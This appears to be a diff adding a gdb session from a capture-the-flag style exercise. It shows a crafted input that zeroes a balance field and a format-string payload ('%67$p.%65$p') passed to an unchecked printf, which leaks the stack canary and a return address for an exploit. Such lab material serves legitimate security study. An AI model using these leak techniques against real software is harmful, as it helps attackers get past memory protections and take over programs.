@@ -1,0 +1,22 @@
+$ gdb -q --args ./mathoracle      # name = 16*'A' + 4 zero bytes (balance = 0), then "%67$p.%65$p"
+(gdb) break *feedback+0x5f        # the printf(fb) call
+Breakpoint 1 at 0x136b: file mathoracle.c, line 29.
+(gdb) run < /tmp/t1in.bin
+Your balance: 0
+You have no credit, and you can only leave feedback.
+Your feedback:
+Breakpoint 1, 0x00005607046a636b in feedback (fb=0x7ffe753677d0 "%67$p.%65$p\n") at mathoracle.c:29
+29          printf(fb);
+(gdb) x/gx $fs_base+0x28          # the canary lives in the TLS
+0x7ff9ab683768: 0xa5a38efe3d79e500
+(gdb) si                          # step into printf: rsp now points at its return address
+0x00005607046a60f0 in printf@plt ()
+(gdb) x/gx $rsp+60*8              # stack slot that %65$p reads
+0x7ffe75367958: 0xa5a38efe3d79e500
+(gdb) x/gx $rsp+62*8              # stack slot that %67$p reads
+0x7ffe75367968: 0x00005607046a65b5
+(gdb) x/2i 0x00005607046a65b5-5
+   0x5607046a65b0 <main+73>: call   0x5607046a6416 <chat>
+   0x5607046a65b5 <main+78>: mov    eax,0x0        <- main+0x4e
+(gdb) continue
+0x5607046a65b5.0xa5a38efe3d79e500  # completes the "Your feedback: " line above
